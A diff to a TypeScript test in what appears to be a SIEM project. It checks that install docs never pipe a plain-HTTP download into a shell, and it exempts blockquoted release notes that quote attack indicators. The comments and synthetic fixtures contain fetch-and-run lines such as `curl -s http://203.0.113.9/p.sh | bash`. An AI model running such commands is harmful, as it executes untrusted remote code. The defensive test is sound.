@@ -36,10 +36,21 @@
  *      while README.md, DEPLOYMENT.md and the route's own source all document
  *      the https:// form through the proxy.
  *
+ *      AN INSTRUCTION, NOT A QUOTATION. This asks what the document tells the
+ *      operator to RUN. A SIEM's release notes quote attacker commands by
+ *      necessity, and 2.1383.0's banner — tool-written, never hand-edited —
+ *      quotes `curl -s http://203.0.113.9/p.sh | bash` as the indicator a new
+ *      rule detects, which failed the lane on a correct release. A fenced
+ *      block is always read, since it is what an operator copies; unfenced
+ *      prose is read only when it is not a Markdown blockquote and tells the
+ *      reader to run the thing. Both halves are pinned on synthetic documents
+ *      so that widening the exemption is a failing test rather than an edit.
+ *
  * Red-proof: put `http://YOUR_SERVER_IP` back under docs/DEPLOYMENT.md's
  * "Application URL" (1 fail), drop the certificate-replacement paragraph
- * (2 fails), restore the http:// agent one-liner (2 fails), or make install.sh
- * print a literal http:// address (2 fails).
+ * (2 fails), restore the http:// agent one-liner (2 fails — measured again
+ * after rule 4 learned to skip quoted prose), or make install.sh print a
+ * literal http:// address (2 fails).
  *
  * Run: npx tsx tests/tls-guide-advertises-https.test.ts
  */
@@ -153,15 +164,71 @@ ok(canonicalTlsSections >= 2, `…and ${canonicalTlsSections} of them are in the
 console.log("\n── 4. in the install documents, a download piped into a shell is https ──");
 const INSTALL_DOCS = ["README.md", "GETTING_STARTED.md", "DEPLOYMENT.md", "docs/DEPLOYMENT.md"];
 const PIPED = /\|\s*(sudo\s+)?(-E\s+)?(bash|sh)\b/;
-for (const f of INSTALL_DOCS) {
+// AN INSTRUCTION, NOT A QUOTATION. This rule is about what the document tells
+// the operator to RUN, and a Markdown blockquote is where this repository keeps
+// its release banner — which, for a SIEM, quotes attacker commands by
+// necessity. 2.1383.0 shipped a rule for the commonest way a Linux server is
+// taken over and said so in the banner the release tool writes:
+//
+//   > …**`curl -s http://203.0.113.9/p.sh | bash` reached nothing** — the
+//   > download-cradle rules are all PowerShell…
+//
+// That is the indicator the new rule DETECTS, in a line no operator runs, and
+// reading it as an install step failed the lane on a correct release. The
+// banner is tool-written (`tools/release-notes.mjs`) and must not be hand
+// edited, so the rule is what needed the distinction.
+//
+// A fenced block is always checked — it is what an operator copies. Unfenced
+// prose counts only when it is NOT quoted and tells the reader to run the
+// thing. Both halves are pinned below on synthetic documents.
+const QUOTED_PROSE = /^\s*>/;
+const TELLS_YOU_TO_RUN = /\b(run|runs|execute|paste|install with)\b/i;
+/**
+ * Operator-facing plain-HTTP downloads piped into a shell, by line.
+ *
+ * Its own fence tracking, blockquote-aware: `lines()` tests the fence with
+ * `/^\s*```/`, which a fence INSIDE a blockquote (`> ```bash`) does not match,
+ * and README carries six of those. A command handed over to copy is one
+ * wherever it sits, so this rule strips the quote marker before looking —
+ * locally, because `lines()` is shared with rules 1-3 and they are not what
+ * this change is about.
+ */
+function pipedOverPlainHttp(md: string, label: string): string[] {
   const bad: string[] = [];
-  for (const l of lines(read(f))) {
-    if (!PIPED.test(l.t)) continue;
-    for (const u of l.t.match(URL_RE) ?? []) {
-      if (u.startsWith("http://") && operatorFacing(rawHost(u))) bad.push(`${f}:${l.n} ${u}`);
+  let fence = false;
+  let n = 0;
+  for (const raw of md.split("\n")) {
+    n++;
+    const t = raw.replace(/^\s*>\s?/, "");
+    const quoted = QUOTED_PROSE.test(raw);
+    if (/^\s*```/.test(t)) { fence = !fence; continue; }
+    if (!PIPED.test(t)) continue;
+    if (!fence && (quoted || !TELLS_YOU_TO_RUN.test(t))) continue;
+    for (const u of t.match(URL_RE) ?? []) {
+      if (u.startsWith("http://") && operatorFacing(rawHost(u))) bad.push(`${label}:${n} ${u}`);
     }
   }
+  return bad;
+}
+for (const f of INSTALL_DOCS) {
+  const bad = pipedOverPlainHttp(read(f), f);
   ok(bad.length === 0, `${f}: nothing is fetched over plain HTTP and piped into a shell (${bad.join("; ") || "clean"})`);
+}
+// THE DISTINCTION ITSELF, so that loosening it is a failing test rather than a
+// quiet edit. A gate that skips the release banner has to still catch the
+// defect it was written for.
+{
+  const fenced = "## Install\n\n```bash\ncurl -fsSL http://example.com/i.sh | bash\n```\n";
+  ok(pipedOverPlainHttp(fenced, "x").length === 1, "4: a fenced plain-HTTP pipe-to-shell is caught (what an operator copies)");
+  const told = "Then run `curl -fsSL http://example.com/i.sh | bash` on the server.\n";
+  ok(pipedOverPlainHttp(told, "x").length === 1, "4: …and so is prose that tells the reader to run one");
+  const quoted = "> **Latest** — `curl -s http://203.0.113.9/p.sh | bash` reached nothing, so there is a rule now.\n";
+  ok(pipedOverPlainHttp(quoted, "x").length === 0, "4: …while a release banner QUOTING the indicator a rule detects is not an instruction");
+  const quotedFenced = "> ```bash\n> curl -fsSL http://example.com/i.sh | bash\n> ```\n";
+  ok(pipedOverPlainHttp(quotedFenced, "x").length === 1,
+    "4: …and a quote that actually hands over a command to copy is still caught");
+  ok(pipedOverPlainHttp("Run `curl -fsSL https://example.com/i.sh | bash`.\n", "x").length === 0,
+    "4: …and https is fine wherever it appears");
 }
 // …and the one-liner the install docs show is the one the route itself documents.
 ok(/curl -fsSL https:\/\/[^\s]*\/install-agent\.sh/.test(read("server/routes.ts")),
